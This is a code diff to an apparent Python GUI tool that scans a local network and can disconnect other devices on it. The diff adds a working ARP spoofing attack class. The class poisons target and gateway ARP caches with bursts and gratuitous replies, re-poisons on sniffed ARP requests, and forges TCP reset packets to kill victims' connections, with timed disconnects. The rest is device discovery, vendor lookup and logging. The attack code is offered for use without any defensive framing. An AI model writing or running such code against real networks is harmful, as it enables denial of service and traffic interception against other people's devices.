@@ -15,7 +15,7 @@ def is_admin():
 # ── Scapy ────────────────────────────────────────────────────
 SCAPY_AVAILABLE = False; SCAPY_ERROR = None
 try:
-    from scapy.all import ARP, Ether, srp, getmacbyip, conf, get_if_list, get_if_hwaddr
+    from scapy.all import ARP, Ether, IP, TCP, AsyncSniffer, srp, sendp, getmacbyip, conf, get_if_list, get_if_hwaddr
     conf.verb = 0; SCAPY_AVAILABLE = True
 except ImportError as e: SCAPY_ERROR = f"Not installed: {e}"
 except Exception as e:   SCAPY_ERROR = str(e)
@@ -24,15 +24,36 @@ NETIFACES_AVAILABLE = False
 try: import netifaces; NETIFACES_AVAILABLE = True
 except: pass
 
+def norm_mac(mac):
+    if not mac or mac == "-": return "-"
+    cleaned = re.sub(r'[^0-9A-Fa-f]', '', str(mac))
+    if len(cleaned) != 12: return str(mac).strip().upper().replace('-', ':')
+    return ':'.join(cleaned[i:i+2] for i in range(0, 12, 2)).upper()
+
 OUI_DB = {
     "00:1E:C2":"Apple","3C:22:FB":"Apple","F0:18:98":"Apple","A4:83:E7":"Apple",
-    "00:26:BB":"Apple","7C:D1:C3":"Apple","58:6D:8F":"Samsung","00:21:D1":"Samsung",
-    "34:23:BA":"Samsung","64:B4:73":"Xiaomi","98:FA:E3":"Xiaomi","9C:99:A0":"Xiaomi",
-    "00:E0:FC":"Huawei","04:C0:6F":"Huawei","48:46:FB":"Huawei","C0:EE:FB":"OnePlus",
-    "94:65:2D":"OnePlus","54:60:09":"Google","94:EB:2C":"Google","34:02:86":"TP-Link",
-    "54:C8:0F":"TP-Link","60:E3:27":"TP-Link","00:50:56":"VMware","00:0C:29":"VMware",
-    "08:00:27":"VirtualBox","DC:A6:32":"Raspberry Pi","B8:27:EB":"Raspberry Pi",
-    "00:1B:21":"Intel","3C:97:0E":"Intel",
+    "00:26:BB":"Apple","7C:D1:C3":"Apple","AC:BC:32":"Apple","28:CF:E9":"Apple",
+    "F4:5C:89":"Apple","D0:81:7A":"Apple","8C:85:90":"Apple","BC:52:B7":"Apple",
+    "58:6D:8F":"Samsung","00:21:D1":"Samsung","34:23:BA":"Samsung","84:25:DB":"Samsung",
+    "AC:5F:3E":"Samsung","CC:07:AB":"Samsung","F4:7B:5E":"Samsung","50:01:BB":"Samsung",
+    "64:B4:73":"Xiaomi","98:FA:E3":"Xiaomi","9C:99:A0":"Xiaomi","28:6C:07":"Xiaomi",
+    "7C:1D:D9":"Xiaomi","F8:A4:5F":"Xiaomi","50:64:2B":"Xiaomi","04:CF:8C":"Xiaomi",
+    "00:E0:FC":"Huawei","04:C0:6F":"Huawei","48:46:FB":"Huawei","70:72:3C":"Huawei",
+    "C0:EE:FB":"OnePlus","94:65:2D":"OnePlus","AC:37:43":"OnePlus",
+    "54:60:09":"Google","94:EB:2C":"Google","F4:F5:D8":"Google","3C:5A:B4":"Google",
+    "34:02:86":"TP-Link","54:C8:0F":"TP-Link","60:E3:27":"TP-Link","50:C7:BF":"TP-Link",
+    "B0:BE:76":"TP-Link","98:DA:C4":"TP-Link","78:4F:24":"Router/AP",
+    "00:50:56":"VMware","00:0C:29":"VMware","08:00:27":"VirtualBox",
+    "DC:A6:32":"Raspberry Pi","B8:27:EB":"Raspberry Pi","E4:5F:01":"Raspberry Pi",
+    "00:1B:21":"Intel","3C:97:0E":"Intel","60:FF:9E":"Intel/Realtek","A4:C3:F0":"Intel",
+    "00:E0:4C":"Realtek","52:54:00":"QEMU/KVM","00:15:5D":"Hyper-V",
+    "30:AE:A4":"Espressif","24:0A:C4":"Espressif","EC:FA:BC":"Espressif",
+    "18:B4:30":"Nest","44:65:0D":"Amazon","FC:65:DE":"Amazon","74:C2:46":"Amazon",
+    "B0:A7:37":"Roku","D8:31:34":"Roku","00:04:20":"Logitech",
+    "2C:F0:5D":"MSI","18:31:BF":"ASUS","04:D4:C4":"ASUS","AC:9E:17":"ASUS",
+    "00:14:BF":"Linksys","C0:56:27":"Linksys","20:4E:7F":"Netgear","A4:2B:8C":"Netgear",
+    "D4:BE:D9":"Dell","F8:BC:12":"Dell","3C:D9:2B":"HP","94:57:A5":"HP",
+    "54:EE:75":"Lenovo","98:FA:9B":"Lenovo","00:D9:D1":"Sony","7C:BB:8A":"Nintendo",
 }
 
 BASEDIR = os.path.dirname(os.path.abspath(__file__))
@@ -192,51 +213,215 @@ class TimedDisconnectDialog(tk.Toplevel):
 # ARP SPOOFER
 # ══════════════════════════════════════════════════════════════
 class ARPSpoofer:
-    def __init__(self,gw_ip,gw_mac,my_mac=None):
-        self.gw_ip=gw_ip; self.gw_mac=gw_mac
-        self.my_mac=my_mac or self._mymac()
-        self.targets={}; self._timers={}
+    def __init__(self, gw_ip, gw_mac, my_mac=None, iface=None):
+        self.gw_ip = gw_ip
+        self.gw_mac = norm_mac(gw_mac) if gw_mac else None
+        self.iface = iface or (conf.iface if SCAPY_AVAILABLE else None)
+        self.my_mac = norm_mac(my_mac) if my_mac else self._mymac()
+        self.targets = {}
+        self._timers = {}
+        self._events = {}
+        self._sock = None
+        self._sock_lock = threading.Lock()
+        self._sniffer = None
+        self._sniffer_lock = threading.Lock()
+
     def _mymac(self):
         try:
-            if SCAPY_AVAILABLE: return get_if_hwaddr(conf.iface)
+            if SCAPY_AVAILABLE:
+                m = get_if_hwaddr(self.iface or conf.iface)
+                if m and m != "00:00:00:00:00:00":
+                    return norm_mac(m)
         except: pass
         return "00:00:00:00:00:00"
-    def start_attack(self,tip,tmac,cb=None,hours=None,rcb=None):
-        if tip in self.targets and self.targets[tip].get('active'): return False
-        self.targets[tip]={'mac':tmac,'active':True,'packets':0,'start':time.time(),'hours':hours}
+
+    def _get_sock(self):
+        with self._sock_lock:
+            if self._sock is None:
+                self._sock = conf.L2socket(iface=self.iface)
+            return self._sock
+
+    def _close_sock(self):
+        with self._sock_lock:
+            if self._sock is not None:
+                try: self._sock.close()
+                except: pass
+                self._sock = None
+
+    def _send_pkts(self, pkts):
+        try:
+            sock = self._get_sock()
+            with self._sock_lock:
+                for p in pkts:
+                    sock.send(p)
+        except Exception:
+            self._close_sock()
+            sendp(pkts, iface=self.iface, verbose=0)
+
+    def _build_pkts(self, tip, tmac):
+        pkt_to_target = Ether(dst=tmac, src=self.my_mac) / ARP(
+            op=2, pdst=tip, hwdst=tmac, psrc=self.gw_ip, hwsrc=self.my_mac
+        )
+        pkt_to_gw = Ether(dst=self.gw_mac, src=self.my_mac) / ARP(
+            op=2, pdst=self.gw_ip, hwdst=self.gw_mac, psrc=tip, hwsrc=self.my_mac
+        )
+        pkt_grat_target = Ether(dst=tmac, src=self.my_mac) / ARP(
+            op=1, pdst=self.gw_ip, hwdst="00:00:00:00:00:00", psrc=self.gw_ip, hwsrc=self.my_mac
+        )
+        pkt_grat_gw = Ether(dst=self.gw_mac, src=self.my_mac) / ARP(
+            op=1, pdst=tip, hwdst="00:00:00:00:00:00", psrc=tip, hwsrc=self.my_mac
+        )
+        return pkt_to_target, pkt_to_gw, pkt_grat_target, pkt_grat_gw
+
+    def _on_pkt(self, pkt):
+        try:
+            if pkt.haslayer(ARP):
+                arp = pkt[ARP]
+                if arp.op == 1:
+                    # Target asking who-has gateway -> immediately poison target
+                    t = self.targets.get(arp.psrc)
+                    if t and t.get('active') and arp.pdst == self.gw_ip:
+                        pkts = t.get('pkts')
+                        if pkts:
+                            self._send_pkts([pkts[0], pkts[2]])
+                            t['packets'] += 2
+                    # Gateway asking who-has target -> immediately poison gateway
+                    elif arp.psrc == self.gw_ip:
+                        t = self.targets.get(arp.pdst)
+                        if t and t.get('active'):
+                            pkts = t.get('pkts')
+                            if pkts:
+                                self._send_pkts([pkts[1], pkts[3]])
+                                t['packets'] += 2
+            elif pkt.haslayer(IP) and pkt.haslayer(TCP):
+                ip_l = pkt[IP]
+                t = self.targets.get(ip_l.src)
+                if t and t.get('active') and norm_mac(pkt[Ether].dst) == self.my_mac:
+                    tcp_l = pkt[TCP]
+                    # Kill active non-RST/FIN TCP connections immediately
+                    if not (tcp_l.flags & 0x05):
+                        payload_len = len(tcp_l.payload) if tcp_l.payload else 0
+                        rst = Ether(dst=t['mac'], src=self.my_mac) / IP(
+                            src=ip_l.dst, dst=ip_l.src
+                        ) / TCP(
+                            sport=tcp_l.dport, dport=tcp_l.sport,
+                            seq=tcp_l.ack, ack=tcp_l.seq + max(1, payload_len),
+                            flags="RA"
+                        )
+                        self._send_pkts([rst])
+        except Exception:
+            pass
+
+    def _start_sniffer(self):
+        with self._sniffer_lock:
+            if self._sniffer is not None:
+                return
+            try:
+                self._sniffer = AsyncSniffer(
+                    iface=self.iface, filter="arp or tcp",
+                    store=False, prn=self._on_pkt
+                )
+                self._sniffer.start()
+            except Exception:
+                self._sniffer = None
+
+    def _stop_sniffer(self):
+        with self._sniffer_lock:
+            if self._sniffer is not None:
+                try: self._sniffer.stop()
+                except: pass
+                self._sniffer = None
+
+    def start_attack(self, tip, tmac, cb=None, hours=None, rcb=None, err_cb=None):
+        tmac = norm_mac(tmac)
+        if not self.gw_ip or not self.gw_mac or self.gw_mac == "-":
+            if err_cb: err_cb(tip, "Router MAC unknown — scan first")
+            return False
+        if not self.my_mac or self.my_mac == "00:00:00:00:00:00" or self.my_mac == "-":
+            self.my_mac = self._mymac()
+        if not tmac or tmac == "-":
+            if err_cb: err_cb(tip, f"Target MAC unknown for {tip}")
+            return False
+        if tip in self.targets and self.targets[tip].get('active'):
+            return False
+
+        stop_ev = threading.Event()
+        self._events[tip] = stop_ev
+        pkts = list(self._build_pkts(tip, tmac))
+        self.targets[tip] = {
+            'mac': tmac, 'active': True, 'packets': 0,
+            'start': time.time(), 'hours': hours, 'pkts': pkts
+        }
+        self._start_sniffer()
+
         def spoof():
-            while self.targets.get(tip,{}).get('active'):
-                try:
-                    from scapy.all import sendp
-                    sendp(Ether(dst=tmac,src=self.my_mac)/ARP(op=2,pdst=tip,hwdst=tmac,psrc=self.gw_ip,hwsrc=self.my_mac),verbose=0)
-                    sendp(Ether(dst=self.gw_mac,src=self.my_mac)/ARP(op=2,pdst=self.gw_ip,hwdst=self.gw_mac,psrc=tip,hwsrc=self.my_mac),verbose=0)
-                    self.targets[tip]['packets']+=2
-                    if cb: cb(tip,self.targets[tip]['packets'])
-                    time.sleep(0.5)
-                except Exception as e: print(f"Spoof: {e}"); break
-            self._restore(tip,tmac)
-        threading.Thread(target=spoof,daemon=True).start()
-        if hours and hours>0:
+            try:
+                # Initial rapid burst for instant poisoning
+                for _ in range(8):
+                    if stop_ev.is_set(): break
+                    self._send_pkts(pkts)
+                    self.targets[tip]['packets'] += len(pkts)
+                    stop_ev.wait(0.02)
+                if cb and self.targets.get(tip, {}).get('active'):
+                    cb(tip, self.targets[tip]['packets'])
+
+                last_cb = self.targets[tip]['packets']
+                while self.targets.get(tip, {}).get('active') and not stop_ev.is_set():
+                    self._send_pkts(pkts)
+                    self.targets[tip]['packets'] += len(pkts)
+                    if cb and (self.targets[tip]['packets'] - last_cb) >= 40:
+                        last_cb = self.targets[tip]['packets']
+                        cb(tip, last_cb)
+                    stop_ev.wait(0.15)
+            except Exception as e:
+                if tip in self.targets:
+                    self.targets[tip]['active'] = False
+                if err_cb:
+                    err_cb(tip, str(e))
+            finally:
+                self._restore(tip, tmac)
+                if not any(v.get('active') for v in self.targets.values()):
+                    self._stop_sniffer()
+
+        threading.Thread(target=spoof, daemon=True).start()
+        if hours and hours > 0:
             def _auto():
                 self.stop(tip)
                 if rcb: rcb(tip)
-            t=threading.Timer(hours*3600,_auto); t.daemon=True; t.start(); self._timers[tip]=t
+            t = threading.Timer(hours * 3600, _auto)
+            t.daemon = True; t.start()
+            self._timers[tip] = t
         return True
-    def stop(self,tip):
-        if tip in self.targets: self.targets[tip]['active']=False
-        if tip in self._timers: self._timers[tip].cancel(); del self._timers[tip]
-    def _restore(self,tip,tmac):
+
+    def stop(self, tip):
+        if tip in self.targets: self.targets[tip]['active'] = False
+        if tip in self._events: self._events[tip].set()
+        if tip in self._timers:
+            self._timers[tip].cancel(); del self._timers[tip]
+        if not any(v.get('active') for v in self.targets.values()):
+            self._stop_sniffer()
+
+    def _restore(self, tip, tmac):
         try:
-            from scapy.all import sendp
-            sendp(Ether(dst=tmac,src=self.gw_mac)/ARP(op=2,pdst=tip,hwdst=tmac,psrc=self.gw_ip,hwsrc=self.gw_mac),count=5,verbose=0)
-            sendp(Ether(dst=self.gw_mac,src=tmac)/ARP(op=2,pdst=self.gw_ip,hwdst=self.gw_mac,psrc=tip,hwsrc=tmac),count=5,verbose=0)
-        except Exception as e: print(f"Restore: {e}")
+            r_target = Ether(dst=tmac, src=self.gw_mac) / ARP(
+                op=2, pdst=tip, hwdst=tmac, psrc=self.gw_ip, hwsrc=self.gw_mac
+            )
+            r_gw = Ether(dst=self.gw_mac, src=tmac) / ARP(
+                op=2, pdst=self.gw_ip, hwdst=self.gw_mac, psrc=tip, hwsrc=tmac
+            )
+            self._send_pkts([r_target, r_gw] * 5)
+        except Exception as e:
+            print(f"Restore: {e}")
+
     def stop_all(self):
         for ip in list(self.targets): self.stop(ip)
-    def is_atk(self,ip): return self.targets.get(ip,{}).get('active',False)
-    def eta(self,ip):
-        t=self.targets.get(ip,{}); h=t.get('hours'); s=t.get('start')
-        return max(0,h*3600-(time.time()-s)) if h and s and t.get('active') else None
+        self._stop_sniffer()
+        self._close_sock()
+
+    def is_atk(self, ip): return self.targets.get(ip, {}).get('active', False)
+    def eta(self, ip):
+        t = self.targets.get(ip, {}); h = t.get('hours'); s = t.get('start')
+        return max(0, h * 3600 - (time.time() - s)) if h and s and t.get('active') else None
 
 
 # ══════════════════════════════════════════════════════════════
@@ -1180,7 +1365,7 @@ class NetworkScanner:
 
         self.devices={}
         self.router_ip=None; self.router_mac=None
-        self.my_ip=None; self.my_mac=None; self.network=None
+        self.my_ip=None; self.my_mac=None; self.network=None; self.active_iface=None
         self.scanning=False; self.spoofer=None
         self.device_names=DeviceNames()
         self.device_history=DeviceHistory()
@@ -1412,12 +1597,105 @@ class NetworkScanner:
         except: pass
         for i,(val,k) in enumerate(items): self.tree.move(k,"",i)
 
-    # ── Logging ──────────────────────────────────────────────
-    def log(self,msg,level="info"):
-        ts=datetime.now().strftime("%H:%M:%S")
-        self.console.insert(tk.END,f"[{ts}] ","dim")
-        self.console.insert(tk.END,f"{msg}\n",level)
-        self.console.see(tk.END); self.root.update_idletasks()
+    # ── Logging (thread-safe) ─────────────────────────────────
+    def _log_ui(self, msg, level="info"):
+        ts = datetime.now().strftime("%H:%M:%S")
+        self.console.insert(tk.END, f"[{ts}] ", "dim")
+        self.console.insert(tk.END, f"{msg}\n", level)
+        self.console.see(tk.END)
+
+    def log(self, msg, level="info"):
+        if threading.current_thread() is threading.main_thread():
+            self._log_ui(msg, level)
+        else:
+            self.root.after(0, lambda m=msg, l=level: self._log_ui(m, l))
+
+    def _set_method_stat(self, text):
+        if threading.current_thread() is threading.main_thread():
+            self.stats['method'].config(text=text)
+        else:
+            self.root.after(0, lambda t=text: self.stats['method'].config(text=t))
+
+    def _sync_spoofer(self):
+        if not (self.router_ip and self.router_mac):
+            return
+        if not self.spoofer:
+            self.spoofer = ARPSpoofer(self.router_ip, self.router_mac, self.my_mac, self.active_iface)
+        else:
+            self.spoofer.gw_ip = self.router_ip
+            self.spoofer.gw_mac = norm_mac(self.router_mac)
+            if self.my_mac and self.my_mac != "00:00:00:00:00:00":
+                self.spoofer.my_mac = norm_mac(self.my_mac)
+            if self.active_iface:
+                self.spoofer.iface = self.active_iface
+
+    def _detect_network(self):
+        self.router_ip = None; self.my_ip = None; self.network = None
+        self.my_mac = None; self.active_iface = None
+
+        # 1) netifaces (if installed)
+        if NETIFACES_AVAILABLE:
+            try:
+                gws = netifaces.gateways()
+                gw = gws.get('default', {}).get(netifaces.AF_INET)
+                if gw:
+                    self.router_ip = gw[0]; iface = gw[1]
+                    addrs = netifaces.ifaddresses(iface)
+                    if netifaces.AF_INET in addrs:
+                        info = addrs[netifaces.AF_INET][0]
+                        self.my_ip = info.get('addr'); mask = info.get('netmask')
+                        if self.my_ip and mask:
+                            self.network = str(ipaddress.IPv4Network(f"{self.my_ip}/{mask}", strict=False))
+                    if netifaces.AF_LINK in addrs:
+                        self.my_mac = norm_mac(addrs[netifaces.AF_LINK][0].get('addr', ''))
+            except: pass
+
+        # 2) Scapy routing table (works out-of-the-box on Windows/Linux/macOS)
+        if SCAPY_AVAILABLE:
+            try:
+                iface, scapy_ip, scapy_gw = conf.route.route("0.0.0.0")
+                if iface:
+                    self.active_iface = iface
+                    conf.iface = iface
+                if not self.my_ip and scapy_ip and scapy_ip != "0.0.0.0":
+                    self.my_ip = scapy_ip
+                if not self.router_ip and scapy_gw and scapy_gw != "0.0.0.0":
+                    self.router_ip = scapy_gw
+                if not self.my_mac and self.active_iface:
+                    m = get_if_hwaddr(self.active_iface)
+                    if m and m != "00:00:00:00:00:00":
+                        self.my_mac = norm_mac(m)
+                if not self.network and self.my_ip:
+                    # Find exact subnet mask from Scapy routes
+                    for net, msk, gw, ifc, addr, _ in conf.route.routes:
+                        if addr == self.my_ip and msk not in (0, 0xFFFFFFFF):
+                            net_ip = ipaddress.IPv4Address(net)
+                            msk_ip = ipaddress.IPv4Address(msk)
+                            self.network = str(ipaddress.IPv4Network(f"{net_ip}/{msk_ip}", strict=False))
+                            break
+            except: pass
+
+        # 3) OS fallback (Windows route print / ipconfig)
+        if (not self.router_ip or not self.my_ip) and platform.system() == "Windows":
+            try:
+                r = subprocess.run(["route", "print", "0.0.0.0"], capture_output=True, text=True, creationflags=subprocess.CREATE_NO_WINDOW, timeout=3)
+                for line in r.stdout.splitlines():
+                    m = re.search(r'0\.0\.0\.0\s+0\.0\.0\.0\s+(\d+\.\d+\.\d+\.\d+)\s+(\d+\.\d+\.\d+\.\d+)', line)
+                    if m:
+                        if not self.router_ip: self.router_ip = m.group(1)
+                        if not self.my_ip: self.my_ip = m.group(2)
+                        break
+            except: pass
+
+        # 4) Socket fallback for my_ip + /24 guess only as last resort
+        if not self.my_ip:
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s.connect(("8.8.8.8", 80))
+            self.my_ip = s.getsockname()[0]; s.close()
+        if not self.router_ip and self.my_ip:
+            p = self.my_ip.split('.'); self.router_ip = '.'.join(p[:3]) + '.1'
+        if not self.network and self.my_ip:
+            p = self.my_ip.split('.'); self.network = '.'.join(p[:3]) + '.0/24'
 
     # ── Diagnostics ──────────────────────────────────────────
     def run_diagnostics(self):
@@ -1429,43 +1707,44 @@ class NetworkScanner:
             self.log(f"{'✅' if npcap else '❌'} Npcap: {'OK' if npcap else 'NOT INSTALLED → https://npcap.com/'}","success" if npcap else "error")
         self.log("","info"); self.log("🌐 DETECTING NETWORK...","info")
         try:
-            if NETIFACES_AVAILABLE:
-                gws=netifaces.gateways(); gw=gws.get('default',{}).get(netifaces.AF_INET)
-                if gw:
-                    self.router_ip=gw[0]; iface=gw[1]
-                    addrs=netifaces.ifaddresses(iface)
-                    if netifaces.AF_INET in addrs:
-                        info=addrs[netifaces.AF_INET][0]; self.my_ip=info.get('addr'); mask=info.get('netmask')
-                        if self.my_ip and mask:
-                            self.network=str(ipaddress.IPv4Network(f"{self.my_ip}/{mask}",strict=False))
-                    if netifaces.AF_LINK in addrs:
-                        self.my_mac=addrs[netifaces.AF_LINK][0].get('addr','').upper()
-            if not self.my_ip:
-                s=socket.socket(socket.AF_INET,socket.SOCK_DGRAM); s.connect(("8.8.8.8",80))
-                self.my_ip=s.getsockname()[0]; s.close()
-                p=self.my_ip.split('.'); self.router_ip='.'.join(p[:3])+'.1'; self.network='.'.join(p[:3])+'.0/24'
-            if not self.my_mac and SCAPY_AVAILABLE:
-                try: self.my_mac=get_if_hwaddr(conf.iface).upper()
-                except: pass
-            self.log(f"✅ Your IP: {self.my_ip}","success"); self.log(f"✅ Router: {self.router_ip}","success"); self.log(f"✅ Network: {self.network}","success")
-            self.router_mac=self.get_mac(self.router_ip)
+            self._detect_network()
+            self.log(f"✅ Your IP: {self.my_ip}  (MAC: {self.my_mac or '?'})","success")
+            self.log(f"✅ Router: {self.router_ip}","success")
+            self.log(f"✅ Network: {self.network}","success")
+            self.router_mac = self.get_mac(self.router_ip)
             if self.router_mac:
                 self.log(f"✅ Router MAC: {self.router_mac}","success")
-                self.spoofer=ARPSpoofer(self.router_ip,self.router_mac,self.my_mac)
+                self._sync_spoofer()
+            else:
+                self.log("⚠️ Router MAC not resolved yet (will retry on scan/disconnect)","warning")
             self.network_entry.delete(0,tk.END); self.network_entry.insert(0,self.network or "192.168.1.0/24")
-            self.status_label.config(text=f"Router: {self.router_ip} | You: {self.my_ip}")
+            self.status_label.config(text=f"Router: {self.router_ip} ({self.router_mac or '?'}) | You: {self.my_ip}")
         except Exception as e:
             self.log(f"❌ {e}","error"); self.network_entry.insert(0,"192.168.1.0/24")
         self.log(f"✏️ Saved names: {len(self.device_names.names)}  |  History: {len(self.device_history.history)}","info")
         self.log("="*48,"info"); self.log("✅ Ready. Click SCAN.","success"); self.log("="*48,"info")
 
     # ── MAC helpers ──────────────────────────────────────────
-    def get_mac(self,ip):
-        if SCAPY_AVAILABLE:
+    def get_mac(self, ip):
+        if not ip: return None
+        if SCAPY_AVAILABLE and is_admin():
             try:
-                m=getmacbyip(ip)
-                if m: return m.upper()
+                ans, _ = srp(
+                    Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
+                    iface=self.active_iface or conf.iface,
+                    timeout=1.5, retry=1, verbose=0
+                )
+                for _, r in ans:
+                    if r.hwsrc: return norm_mac(r.hwsrc)
             except: pass
+            try:
+                m = getmacbyip(ip)
+                if m and m != "ff:ff:ff:ff:ff:ff": return norm_mac(m)
+            except: pass
+        # Check OS ARP cache, and if missing, ping once to populate ARP cache
+        m = self._mac_cache(ip)
+        if m: return m
+        self.ping_ms(ip)
         return self._mac_cache(ip)
 
     def _mac_cache(self,ip):
@@ -1536,59 +1815,84 @@ class NetworkScanner:
         threading.Thread(target=self._scan_thread,args=(network,method),daemon=True).start()
 
     def _scan_thread(self,network,method):
-        all_d={}; new_macs=[]
+        all_d={}; new_macs=[]; t_start=time.time()
         try:
-            if method in ["all","ping"]:
-                self.stats['method'].config(text="Ping"); self.log("📡 PING SWEEP...","info")
-                pd=self._ping_sweep(network)
-                self.log(f"✅ Ping: {len(pd)}","success")
-                for d in pd: all_d[d['ip']]=d
-                time.sleep(1)
+            net_obj = ipaddress.IPv4Network(network, strict=False)
+            net_hosts = [str(ip) for ip in net_obj.hosts()]
 
-            if method in ["all","cache","ping"]:
-                self.stats['method'].config(text="Cache"); self.log("📋 ARP CACHE...","info")
-                cd=self.get_arp_cache()
-                for d in cd:
-                    if d['ip'] not in all_d: all_d[d['ip']]=d
-                    elif not all_d[d['ip']].get('mac') or all_d[d['ip']]['mac']=='-': all_d[d['ip']]['mac']=d['mac']
-
+            # 1) ARP Scan first (fastest & most reliable L2 discovery)
             if method in ["all","arp"] and SCAPY_AVAILABLE and is_admin():
-                self.stats['method'].config(text="ARP"); self.log("⚡ ARP SCAN...","info")
-                ad=self._arp_scan(network)
-                for d in ad:
-                    if d['ip'] not in all_d: all_d[d['ip']]=d
-                    elif not all_d[d['ip']].get('mac') or all_d[d['ip']]['mac']=='-': all_d[d['ip']]['mac']=d['mac']
+                self._set_method_stat("ARP"); self.log("⚡ ARP SCAN...","info")
+                for d in self._arp_scan(network):
+                    all_d[d['ip']] = d
 
+            # 2) Ping sweep (skip already-found IPs in 'all' mode)
+            if method in ["all","ping"]:
+                targets = [ip for ip in net_hosts if ip not in all_d] if method=="all" else net_hosts
+                if targets:
+                    self._set_method_stat("Ping"); self.log(f"📡 PING SWEEP ({len(targets)} hosts)...","info")
+                    pd = self._ping_sweep(targets)
+                    self.log(f"✅ Ping: +{len(pd)}","success")
+                    for d in pd:
+                        if d['ip'] not in all_d: all_d[d['ip']] = d
+
+            # 3) OS ARP Cache (single fast read, also fills missing MACs)
+            if method in ["all","cache","ping"]:
+                self._set_method_stat("Cache"); self.log("📋 ARP CACHE...","info")
+                for d in self.get_arp_cache():
+                    ip = d['ip']
+                    try:
+                        if ipaddress.IPv4Address(ip) not in net_obj: continue
+                    except: continue
+                    if ip not in all_d: all_d[ip] = d
+                    elif not all_d[ip].get('mac') or all_d[ip]['mac']=='-': all_d[ip]['mac'] = d['mac']
+
+            # 4) TCP scan (skip already-found IPs in 'all' mode)
             if method in ["all","tcp"]:
-                self.stats['method'].config(text="TCP"); self.log("🔌 TCP SCAN...","info")
-                td=self._tcp_scan(network)
-                for d in td:
-                    if d['ip'] not in all_d: all_d[d['ip']]=d
+                targets = [ip for ip in net_hosts if ip not in all_d] if method=="all" else net_hosts
+                if targets:
+                    self._set_method_stat("TCP"); self.log(f"🔌 TCP SCAN ({len(targets)} hosts)...","info")
+                    for d in self._tcp_scan(targets):
+                        if d['ip'] not in all_d: all_d[d['ip']] = d
 
-            if self.router_ip in all_d and all_d[self.router_ip].get('mac'):
-                self.router_mac=all_d[self.router_ip]['mac']
-                if not self.spoofer: self.spoofer=ARPSpoofer(self.router_ip,self.router_mac,self.my_mac)
-                else: self.spoofer.gw_mac=self.router_mac
+            # Ensure own IP & MAC are present
+            if self.my_ip and self.my_ip not in all_d and self.my_mac:
+                all_d[self.my_ip] = {'ip': self.my_ip, 'mac': self.my_mac, 'ping_ms': 0}
 
-            self.log("🔍 RESOLVING...","info")
-            for ip,dev in all_d.items():
-                try: dev['hostname']=socket.gethostbyaddr(ip)[0]
-                except: dev['hostname']="-"
-                dev['vendor']=self.get_vendor(dev.get('mac','-'))
-                dev['custom_name']=self.device_names.get(dev.get('mac',''))
-                # Ping ms
-                ms=self.ping_ms(ip)
-                dev['ping_ms']=ms
-                # History + new device detection
-                mac=dev.get('mac','-')
-                self.device_history.seen(mac,ip,dev['vendor'])
-                if mac not in self.known_macs and mac!="-":
-                    new_macs.append(dev)
-                    self.known_macs.add(mac)
-                self.devices[ip]=dev
-                self.root.after(0,lambda d=dev:self._add_row(d))
+            # Sync router MAC if found (or resolve explicitly if still missing)
+            if self.router_ip in all_d and all_d[self.router_ip].get('mac') not in (None, '-', ''):
+                self.router_mac = norm_mac(all_d[self.router_ip]['mac'])
+                self._sync_spoofer()
+            elif self.router_ip and not self.router_mac:
+                rm = self.get_mac(self.router_ip)
+                if rm:
+                    self.router_mac = rm
+                    self._sync_spoofer()
 
-            self.stats['method'].config(text="Done ✓")
+            # 5) Parallel Hostname + Ping RTT resolution
+            self._set_method_stat("Resolve"); self.log(f"🔍 RESOLVING {len(all_d)} devices...","info")
+            def _resolve(item):
+                ip, dev = item
+                dev['mac'] = norm_mac(dev.get('mac', '-'))
+                try: dev['hostname'] = socket.gethostbyaddr(ip)[0]
+                except: dev['hostname'] = "-"
+                dev['vendor'] = self.get_vendor(dev['mac'])
+                dev['custom_name'] = self.device_names.get(dev['mac'])
+                if dev.get('ping_ms') is None:
+                    dev['ping_ms'] = self.ping_ms(ip)
+                return ip, dev
+
+            with concurrent.futures.ThreadPoolExecutor(max_workers=64) as ex:
+                for ip, dev in ex.map(_resolve, list(all_d.items())):
+                    mac = dev.get('mac', '-')
+                    self.device_history.seen(mac, ip, dev['vendor'])
+                    if mac not in self.known_macs and mac != "-":
+                        new_macs.append(dev)
+                        self.known_macs.add(mac)
+                    self.devices[ip] = dev
+                    self.root.after(0, lambda d=dev: self._add_row(d))
+
+            self._set_method_stat(f"Done ({time.time()-t_start:.1f}s)")
 
         except Exception as e:
             self.log(f"❌ {e}","error")
@@ -1597,38 +1901,36 @@ class NetworkScanner:
             self.scanning=False
             self.root.after(0,lambda:self.scan_btn.config(state=tk.NORMAL,text="🔍 SCAN ALL"))
             self.root.after(0,self._update_stats)
-            self.root.after(0,lambda:self._upd_device_count())
-            self.log(f"✅ DONE: {len(all_d)} devices","success")
-            # Notify new devices
+            self.root.after(0,self._upd_device_count)
+            self.log(f"✅ DONE: {len(all_d)} devices in {time.time()-t_start:.1f}s","success")
             if new_macs:
                 names=[self.device_names.get(d.get('mac','')) or d.get('vendor') or d['ip'] for d in new_macs]
                 self.root.after(0,lambda:self._notify(f"🔔 {len(new_macs)} new device(s): {', '.join(names[:3])}"))
-                self.stats['new'].config(text=str(len(new_macs)))
+                self.root.after(0,lambda n=len(new_macs):self.stats['new'].config(text=str(n)))
 
-    def _ping_sweep(self,network):
+    def _ping_sweep(self, hosts):
         devs=[]
         try:
-            hosts=list(ipaddress.IPv4Network(network,strict=False).hosts()); total=len(hosts)
-            def ping(ip):
+            def ping(ip_s):
                 try:
-                    ip_s=str(ip)
+                    t0 = time.time()
                     if platform.system()=="Windows":
-                        r=subprocess.run(["ping","-n","1","-w","300",ip_s],capture_output=True,creationflags=subprocess.CREATE_NO_WINDOW,timeout=2)
+                        r=subprocess.run(["ping","-n","1","-w","250",ip_s],capture_output=True,creationflags=subprocess.CREATE_NO_WINDOW,timeout=1.5)
+                        if r.returncode==0:
+                            m=re.search(r'[Tt]ime[=<](\d+)',r.stdout.decode('utf-8','ignore'))
+                            ms=int(m.group(1)) if m else int((time.time()-t0)*1000)
+                            return {'ip':ip_s,'mac':'-','ping_ms':ms}
                     else:
-                        r=subprocess.run(["ping","-c","1","-W","1",ip_s],capture_output=True,timeout=2)
-                    if r.returncode==0: return {'ip':ip_s,'mac':'-'}
+                        r=subprocess.run(["ping","-c","1","-W","1",ip_s],capture_output=True,timeout=1.5)
+                        if r.returncode==0:
+                            m=re.search(r'time[=<]([\d.]+)',r.stdout.decode('utf-8','ignore'))
+                            ms=int(float(m.group(1))) if m else int((time.time()-t0)*1000)
+                            return {'ip':ip_s,'mac':'-','ping_ms':ms}
                 except: pass
